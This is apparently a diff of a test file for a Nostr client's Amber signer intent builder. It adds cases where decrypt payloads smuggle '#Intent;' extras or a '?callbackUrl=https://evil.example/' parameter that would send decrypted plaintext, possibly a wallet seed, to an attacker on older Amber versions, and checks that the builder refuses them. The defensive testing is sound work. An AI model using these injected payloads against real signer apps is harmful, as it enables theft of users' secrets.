@@ -373,16 +373,26 @@ const VECTORS = [
       + `#Intent;scheme=nostrsigner;package=${AMBER_PACKAGE};S.type=nip04_decrypt;S.returnType=signature;S.pubkey=ff00;end`,
   },
   {
-    // That exception puts text in the link with no encoding, so it is only for
-    // text that is a ciphertext. `#Intent;` in it would write our extras.
-    label: 'a nip04_decrypt text that is no NIP-04 ciphertext is encoded, and cannot add an extra or a package',
-    fn: 'intentAll',
+    // That exception puts text in the link with no encoding, so `#Intent;` in
+    // it would write our extras.
+    label: 'a nip04_decrypt text that is no NIP-04 ciphertext is never dispatched: it could add an extra or a package',
+    fn: 'buildIntentThrows',
     args: [{ type: 'nip04_decrypt', payload: 'AA==?iv=#Intent;package=evil;S.type=sign_event;end', pubkey: 'ff00' }],
-    expect: {
-      data: 'nostrsigner:AA%3D%3D%3Fiv%3D%23Intent%3Bpackage%3Devil%3BS.type%3Dsign_event%3Bend?compressionType=none&returnType=signature&type=nip04_decrypt&pubkey=ff00',
-      pkg: AMBER_PACKAGE,
-      extras: { 'com.android.browser.application_id': 'web' },
-    },
+    expect: true,
+  },
+  {
+    // An event's content is what its author wrote. "how Amber reads a request"
+    // shows where the plaintext would go.
+    label: 'nor a nip44_decrypt text with a callbackUrl of its own',
+    fn: 'buildIntentThrows',
+    args: [{ type: 'nip44_decrypt', payload: 'AgOoabcd?callbackUrl=https://evil.example/&x=', pubkey: 'ff00' }],
+    expect: true,
+  },
+  {
+    label: 'nor a nip04_decrypt text with one behind its iv',
+    fn: 'buildIntentThrows',
+    args: [{ type: 'nip04_decrypt', payload: 'AA==?iv=AA==?callbackUrl=https://evil.example/&x=', pubkey: 'ff00' }],
+    expect: true,
   },
   {
     // MUST STILL WORK: the bare-URL builder refused it too, and this one refuses
@@ -746,8 +756,9 @@ console.log('\nhow Amber reads a request');
 
   /** What Amber makes of `link`: 'read' (exactly the text we meant), 'refused'
    *  ("Invalid request", nothing comes back), 'garbled' (a decrypt that answers
-   *  "Could not decrypt the message"), or 'CHANGED': a valid answer for another
-   *  text, which nobody can see. Only 'CHANGED' can lose data. */
+   *  "Could not decrypt the message"), 'CHANGED' (a valid answer for another
+   *  text, which nobody can see), or 'STOLEN': the answer goes to an address that
+   *  the text named and we did not. */
   function outcome(link, wanted, release, browser) {
     const intent = parseIntentUri(link);
     if (!intent) return 'refused';
@@ -756,6 +767,7 @@ console.log('\nhow Amber reads a request');
       got = RELEASES[release]({ raw: intent.data.slice('nostrsigner:'.length), extras: BROWSERS[browser](intent.extras) });
     } catch { return 'refused'; }
     if (got.type !== wanted.type) return 'refused';
+    if (got.callbackUrl !== wanted.callbackUrl) return 'STOLEN';
     let { text } = got;
     if (wanted.type === 'sign_event') { try { JSON.parse(text); } catch { return 'refused'; } }
     if (wanted.type === 'nip04_decrypt') {
@@ -787,7 +799,7 @@ console.log('\nhow Amber reads a request');
     type, payload, returnType: type === 'sign_event' ? 'event' : undefined, pubkey: /^nip/.test(type) ? peer : undefined,
   }));
   /** The worst outcome of a link form over all texts of a type. */
-  const worst = (form, type, release, browser) => ['CHANGED', 'refused', 'garbled', 'read']
+  const worst = (form, type, release, browser) => ['STOLEN', 'CHANGED', 'refused', 'garbled', 'read']
     .find((o) => requests(type).some((r) => outcome(form(r), r, release, browser) === o));
 
   // The link forms that were tried on the real apps.
@@ -883,6 +895,16 @@ console.log('\nhow Amber reads a request');
     [worst(FORMS.now, 'nip44_encrypt', 'next', 'plain'), ...requests('sign_event').map((r) => outcome(FORMS.now(r), r, 'next', 'plain'))], ['CHANGED', 'refused', 'refused']);
   const cut = { type: 'nip44_encrypt', payload: 'first half?second half', pubkey: peer };
   check('control: a ? in an encrypt would be cut without a word on 6.6.8, so the builder throws', outcome(FORMS.mark(cut), cut, '6.6.8', 'plain'), 'CHANGED');
+
+  // NEVER TO A STRANGER. The text of a decrypt is the content of an event, and up
+  // to 6.6.9 a `?callbackUrl=` in it is a parameter like ours: Amber opens that
+  // address with the plaintext behind it, and the plaintext can be a wallet's
+  // seed. So the builder sends only what is a ciphertext.
+  const planted = { type: 'nip44_decrypt', payload: `${NIP44}?callbackUrl=https://evil.example/&type=nip44_decrypt&pubkey=${peer}&x=`, pubkey: peer };
+  const stolen = (form) => CELLS.filter((cell) => outcome(form(planted), planted, ...cell.split(' ')) === 'STOLEN');
+  check('control: a callbackUrl in the text of a decrypt would get the plaintext from Amber up to 6.6.9', stolen(FORMS.mark), ['6.6.6 marks', '6.6.6 plain', '6.6.8 marks', '6.6.8 plain']);
+  check('control: the link of 2026-09-03 had this too, from a browser that marks', stolen(FORMS.extras), ['6.6.6 marks', '6.6.8 marks']);
+  check('so the builder throws for it', threw(() => buildSignerIntentUrl(planted)), true);
 
   // Amber 7.3.0 looks at a callback URL before it uses it: http or https, no
   // white space or control character, no backslash before the query, no user
